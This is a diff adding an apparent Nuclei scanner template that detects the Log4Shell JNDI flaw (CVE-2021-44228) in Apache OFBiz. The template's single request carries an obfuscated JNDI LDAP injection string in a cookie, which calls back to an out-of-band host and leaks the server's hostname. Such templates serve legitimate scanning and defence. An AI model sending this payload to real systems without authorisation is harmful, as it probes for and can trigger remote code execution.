@@ -1,0 +1,40 @@
+id: apache-ofbiz-log4j-rce
+info:
+  name: Apache OFBiz - JNDI Remote Code Execution (Apache Log4j)
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - ofbiz
+  - oast
+  - log4j
+  - rce
+  - apache
+  - jndi
+  - kev
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - 'GET /webtools/control/main HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Cookie: OFBiz.Visitor=${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.cookie.{{interactsh-url}}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
+fingerprint:
+  technologies:
+  - apache
